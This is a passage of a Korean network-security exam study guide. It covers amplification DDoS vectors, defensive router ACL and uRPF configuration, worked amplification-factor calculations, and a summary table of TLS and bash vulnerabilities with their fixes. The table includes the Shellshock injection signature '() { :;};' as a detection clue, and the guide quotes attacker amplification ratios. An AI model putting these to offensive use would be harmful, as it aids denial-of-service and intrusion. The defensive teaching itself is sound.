+<figcaption><b>그림 K19-25</b> 벡터별 응답 모양과 대역폭 증폭 계수. NTP는 패킷 수(PAF)도 크고, Memcached는 바이트(BAF)가 압도적이다. Memcached 응답은 IP 단편이 아니라 약 1,400바이트짜리 UDP 데이터그램(Datagram) 수백 개로 나뉘어 오고, 모두 출발지 포트가 11211이다. 수치는 필기 SECTION 19의 그림과 같은 US-CERT 경보(TA14-017A)의 값이다.</figcaption>
+</figure>
+
+<div class="tip"><strong>답안 쓰는 법 — 포트로 벡터 가리기</strong>
+<ul>
+<li>피해자 쪽 지문에서 <strong>출발지 포트</strong>를 먼저 본다. 53 DNS, 123 NTP, 161 SNMP, 1900 SSDP, 11211 Memcached, 19 CharGen. 그다음 응답 내용(<code>HTTP/1.1 200 OK</code>면 SSDP)과 크기로 확인한다.</li>
+<li>반사 서버 쪽 조치는 벡터마다 한 줄로 쓴다. NTP: <code>noquery</code>·<code>disable monitor</code>. SSDP: WAN의 UDP 1900 차단·UPnP 끄기. Memcached: <code>-U 0</code>·<code>-l 127.0.0.1</code>.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>SSDP 응답은 HTTP 형식이지만 TCP 80이 아니라 <strong>UDP 1900</strong>이다. "HTTP Flood"로 판정하지 않는다.</li>
+<li>Memcached의 큰 응답을 "IP 단편으로 쪼개져 온다"고 쓰면 틀린다. memcached는 UDP 응답마다 8바이트 프레임(Frame) 헤더(요청 ID·순번·전체 데이터그램 수)를 붙여 약 1,400바이트짜리 <strong>독립된 UDP 데이터그램</strong> 여러 개로 나눠 보낸다. 각 데이터그램은 MTU(Maximum Transmission Unit) 안에 들어가 단편화(Fragmentation)되지 않고 모두 출발지 포트 11211을 가지므로 포트로 고를 수 있다. 뒤 단편에 포트가 없어 포트 조건에 안 걸리는 문제는 DNS처럼 응답 하나가 MTU를 넘어 IP 단편화되는 벡터의 이야기다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 12 -->
+<h2 id="s12">12. 증폭 DDoS 공통 대응</h2>
+
+<p><strong>정의.</strong> 증폭 DDoS 대응은 공격이 성립하는 두 전제, 곧 <strong>출발지 위조가 통하는 것</strong>과 <strong>인증 없이 큰 응답을 주는 UDP 서비스가 열려 있는 것</strong>을 각각 끊고, 이미 들어오는 트래픽은 피해자의 회선에 닿기 전에 상위에서 걸러 내는 일이다. 누가 하느냐에 따라 조치가 다르다.</p>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="k19f26t" xmlns="http://www.w3.org/2000/svg"><title id="k19f26t">증폭 DDoS 대응의 네 자리</title><defs><marker id="k19f26a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="15" y="30" width="160" height="70" rx="6" class="bx-cipher"/><text x="95" y="58" class="t-c t-b">봇이 있는 망</text><text x="95" y="80" class="t-c t-s">위조 요청 출발</text>
+<rect x="195" y="30" width="160" height="70" rx="6" class="bx-plain"/><text x="275" y="58" class="t-c t-b">반사 서버</text><text x="275" y="80" class="t-c t-s">NTP·SSDP·Memcached</text>
+<rect x="375" y="30" width="160" height="70" rx="6" class="bx-plain"/><text x="455" y="58" class="t-c t-b">상위 ISP</text><text x="455" y="80" class="t-c t-s">피해자 앞단</text>
+<rect x="555" y="30" width="150" height="70" rx="6" class="bx-key"/><text x="630" y="58" class="t-c t-b">피해자</text><text x="630" y="80" class="t-c t-s">회선·서버</text>
+<path d="M175 65 L193 65" class="ln-bad" marker-end="url(#k19f26a)"/><path d="M355 65 L373 65" class="ln-bad" marker-end="url(#k19f26a)"/><path d="M535 65 L553 65" class="ln-bad" marker-end="url(#k19f26a)"/>
+<rect x="15" y="120" width="160" height="140" rx="6" class="bx-proc"/>
+<text x="95" y="144" class="t-c t-b">출발지 검증</text><text x="95" y="170" class="t-c t-sk">BCP 38(Ingress)</text><text x="95" y="192" class="t-c t-sk">uRPF</text><text x="95" y="214" class="t-c t-sk">봇 감염 치료</text><text x="95" y="244" class="t-c t-s">근본, 모두의 몫</text>
+<rect x="195" y="120" width="160" height="140" rx="6" class="bx-proc"/>
+<text x="275" y="144" class="t-c t-b">서비스 닫기</text><text x="275" y="170" class="t-c t-sk">관리 질의 차단</text><text x="275" y="192" class="t-c t-sk">내부 주소 바인딩</text><text x="275" y="214" class="t-c t-sk">응답 빈도 제한</text><text x="275" y="244" class="t-c t-s">반사 서버 제거</text>
+<rect x="375" y="120" width="160" height="140" rx="6" class="bx-proc"/>
+<text x="455" y="144" class="t-c t-b">상위 차단</text><text x="455" y="170" class="t-c t-sk">출발지 포트 ACL</text><text x="455" y="192" class="t-c t-sk">스크러빙 센터</text><text x="455" y="214" class="t-c t-sk">RTBH</text><text x="455" y="244" class="t-c t-s">회선 포화 방지</text>
+<rect x="555" y="120" width="150" height="140" rx="6" class="bx-proc"/>
+<text x="630" y="144" class="t-c t-b">탐지·요청</text><text x="630" y="170" class="t-c t-sk">플로·IDS 탐지</text><text x="630" y="192" class="t-c t-sk">상위에 차단 요청</text><text x="630" y="214" class="t-c t-sk">서비스 분산</text><text x="630" y="244" class="t-c t-s">자체 방화벽은 한계</text>
+<text x="360" y="288" class="t-c t-s">피해자 방화벽은 회선이 이미 찬 뒤에 동작하므로 회선 포화를 막지 못한다</text>
+</svg>
+<figcaption><b>그림 K19-26</b> 증폭 DDoS 대응의 네 자리. 피해자 혼자 할 수 있는 것은 탐지와 상위 요청뿐이다. 근본 대책은 출발지 위조 차단과 반사 서버 제거로, 피해자가 아닌 다른 망 운영자들의 몫이다. 스크러빙 센터(Scrubbing Center)는 공격 트래픽을 넘겨받아 걸러 내고 정상 트래픽만 돌려보내는 세척 시설, RTBH(Remotely Triggered Black Hole)는 공격 대상 주소로 가는 트래픽을 상위 망에서 통째로 버리게 하는 것이다. 출발지 검증 방법은 아래 ACL 해설에서 푼다.</figcaption>
+</figure>
+
+<pre><code>! 상위 라우터: 공격 중 피해자(203.0.113.50) 보호용 임시 ACL
+ip access-list extended PROTECT-203.0.113.50
+ permit udp host 192.0.2.123 eq ntp host 203.0.113.50
+ deny   udp any eq ntp host 203.0.113.50
+ deny   udp any eq 1900 host 203.0.113.50
+ deny   udp any eq 11211 host 203.0.113.50
+ permit ip any any
+!
+interface GigabitEthernet0/1
+ ip access-group PROTECT-203.0.113.50 in
+!
+! 가입자 쪽 인터페이스: 위조 출발지 차단(uRPF)
+interface GigabitEthernet0/2
+ ip verify unicast source reachable-via rx</code></pre>
+<ul>
+<li>첫 줄: 피해자가 실제로 쓰는 NTP 서버(192.0.2.123)의 응답은 먼저 허용한다. 순서가 바뀌면 피해자의 시간 동기화까지 끊긴다. ACL은 위에서부터 처음 맞는 줄이 적용된다.</li>
+<li><code>deny udp any eq ntp host …</code>: 출발지 포트가 123(ntp)인 UDP를 버린다. 반사 응답은 출발지 포트가 고정되어 있어 이렇게 고를 수 있다. 1900(SSDP), 11211(Memcached)도 같다.</li>
+<li><code>permit ip any any</code>: 확장 ACL(Extended ACL) 끝에는 보이지 않는 "모두 거부"가 있으므로 나머지를 허용하는 줄이 필요하다.</li>
+<li><code>ip verify unicast source reachable-via rx</code>: 엄격(strict) 모드 uRPF(Unicast Reverse Path Forwarding). 들어온 패킷의 출발지로 가는 경로가 그 인터페이스가 아니면 버린다. 가입자가 남의 주소로 위조한 패킷이 나가지 못한다. 이것이 BCP 38(RFC 2827)이 권고하는 출발지 검증이다. ACL 문법 전반은 <a href="k09-router-security.html">CHAPTER 09</a>를 본다.</li>
+</ul>
+
+<h3>계산 문제</h3>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>문제</th><th>풀이</th></tr></thead>
+<tbody>
+<tr><td>봇이 NTP monlist 요청을 100Mbps로 보낸다. BAF 556.9이면 피해자 도착량은?</td><td>100 × 556.9 = 55,690Mbps ≈ 55.7Gbps</td></tr>
+<tr><td>피해자 회선 10Gbps를 SSDP(BAF 30.8)로 채우려면 봇 송신량은?</td><td>10,000 ÷ 30.8 ≈ 324.7Mbps</td></tr>
+<tr><td>Memcached 요청 15바이트에 응답 750,000바이트(예시). 증폭 배수는?</td><td>750,000 ÷ 15 = 50,000배</td></tr>
+<tr><td>NTP 요청 1개에 440바이트 응답 100개(예시), 요청 UDP 페이로드 192바이트(예시). 바이트 배수와 패킷 배수는?</td><td>44,000 ÷ 192 ≈ 229배(바이트), 100배(패킷)</td></tr>
+</tbody>
+</table>
+</div>
+<p>바이트 배수는 요청과 응답을 <strong>같은 기준</strong>(보통 UDP 페이로드)으로 재서 나눈다. 440은 UDP 페이로드 길이이므로 요청도 UDP 페이로드(192)로 잰다. 요청만 이더넷(Ethernet) 프레임 전체로 재면 192 + UDP 8 + IP 20 + 이더넷 헤더 14 = 234바이트가 되어 배수가 작게 나온다.</p>
+
+<div class="tip"><strong>답안 쓰는 법 — 증폭 DDoS 대응 서술형</strong>
+<ul>
+<li>주체별로 나눠 쓴다. ① 반사 서버 운영자: 불필요한 UDP 서비스 차단, 관리 질의 금지, 내부 주소 바인딩(Binding), 응답 빈도 제한. ② 피해자: 상위 ISP·스크러빙 센터에 출발지 포트 기준 차단 요청, 공격 대상 IP를 RTBH로 버려 나머지 서비스 보호. ③ 모든 망 운영자: BCP 38 출발지 검증[Ingress 필터링(Ingress Filtering)·Egress 필터링(Egress Filtering), uRPF].</li>
+<li>"출발지 IP 차단"은 반사 공격에서 오답에 가깝다. 출발지는 정상 서버 수천 곳이다.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>증폭 배수는 "응답 ÷ 요청"이다. 피해자 도착량은 "봇 송신량 × 배수"이며 반사 서버 수와 무관하다.</li>
+<li>BCP 38(Network Ingress Filtering)은 ISP가 가입자 쪽에서 <strong>들어오는</strong> 패킷 가운데 그 가입자에게 할당되지 않은 출발지를 받는 자리에서 버리는 것이다. 가입자 망에서 보면 자기 망에서 <strong>나가는</strong> 위조 출발지를 막는 셈이어서, 가입자 경계에서 하면 Egress 필터링이라 부른다. 어느 쪽이든 위조 패킷이 나오는 망에서 하는 대책이지, 피해자가 적용해서 자기를 지키는 대책이 아니다.</li>
+<li>uRPF 엄격 모드는 경로가 비대칭인 망(여러 상위 회선)에서 정상 패킷을 버릴 수 있다. 그런 곳은 느슨한(loose) 모드를 쓰거나 가입자 쪽에만 엄격 모드를 쓴다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 13 -->
+<h2 id="s13">13. 한눈에 정리</h2>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>사례</th><th>원리 한 줄</th><th>결정적 근거</th><th>대응 핵심</th></tr></thead>
+<tbody>
+<tr><td>Shellshock</td><td>bash가 환경 변수의 함수 정의 뒤 명령까지 실행</td><td>헤더 값이 <code>() { :;};</code>로 시작, <code>/cgi-bin/</code> 대상</td><td>bash 업데이트, CGI 정리, IPS·WAF, 침해 확인</td></tr>
+<tr><td>Heartbleed</td><td>하트비트 payload_length 미검증으로 메모리 과다 읽기</td><td>타입 24 레코드: 레코드 길이 3, 주장 길이 16,384, 큰 응답</td><td>OpenSSL 수정판 → 재시작 → 새 키·재발급 → 폐기</td></tr>
+<tr><td>POODLE</td><td>SSL 3.0으로 하향 후 CBC 패딩 오라클</td><td>SSLv3 허용, 재시도 ClientHello</td><td>SSL 3.0 끄기, TLS_FALLBACK_SCSV</td></tr>
+<tr><td>BEAST</td><td>TLS 1.0의 예측 가능한 IV</td><td>TLSv1.0 + CBC 스위트 허용</td><td>TLS 1.2 이상, AEAD</td></tr>
+<tr><td>CRIME</td><td>TLS 압축 길이로 쿠키 추측</td><td><code>compressors: DEFLATE</code></td><td><code>SSLCompression off</code></td></tr>
+<tr><td>FREAK · Logjam</td><td>512비트 수출용 RSA·DH로 하향</td><td>EXPORT 스위트, (dh 512·1024)</td><td>EXPORT 제거, 2048비트 DH, ECDHE</td></tr>
+<tr><td>DROWN</td><td>같은 키의 SSLv2를 RSA 복호 오라클로</td><td>어느 포트든 SSLv2 supported</td><td>모든 서비스 SSLv2 끄기, 키 분리</td></tr>
+<tr><td>Sweet32</td><td>64비트 블록의 생일 충돌</td><td>3DES 스위트</td><td>3DES 제거</td></tr>
+<tr><td>NTP 증폭</td><td>위조 monlist 요청에 긴 목록 응답</td><td>출발지 포트 123, 수백 바이트 UDP 연속</td><td><code>noquery</code>, <code>disable monitor</code>, 업데이트</td></tr>
+<tr><td>SSDP 증폭</td><td>WAN에서 답하는 UPnP 검색 응답</td><td>출발지 포트 1900, <code>HTTP/1.1 200 OK</code></td><td>WAN UDP 1900 차단, UPnP 끄기</td></tr>
+<tr><td>Memcached 증폭</td><td>저장해 둔 큰 값을 위조 출발지로 꺼냄</td><td>출발지 포트 11211, 약 1,400바이트 UDP 연속</td><td><code>-U 0</code>, <code>-l 127.0.0.1</code></td></tr>
+</tbody>
+</table>
+</div>
+
+<div class="key"><strong>핵심 정리</strong>
+<ul>
+<li>사례형 답안은 이름 → 원리 한 문장 → 지문에서 인용한 근거 두 개 → 즉시·근본·사후 대응.</li>
+<li>Shellshock: 문자열 <code>() {</code>, CGI 경로, 응답 500도 실행됐을 수 있음, 패치 + 침해 확인.</li>
+<li>Heartbleed: 구현 결함, 로그 흔적 없음, 순서는 패치 → 재시작 → 새 키 → 폐기.</li>
+<li>TLS 설계 결함들: 버전(SSL 3.0, TLS 1.0·1.1)·압축·EXPORT·3DES·RC4·SSLv2를 끄면 대부분 사라진다. 설정은 TLS 1.2·1.3 + ECDHE + AEAD.</li>
+<li>증폭 DDoS: 출발지 포트로 벡터를 가리고, 반사 서버는 닫고, 피해자는 상위에서 거르고, 모두가 출발지 위조를 막는다.</li>
+<li>포트: NTP 123, SSDP 1900, Memcached 11211. 배수: NTP 556.9, SSDP 30.8, Memcached 최대 약 51,000(US-CERT).</li>
+</ul>
+</div>
+
+</body>
+</html>
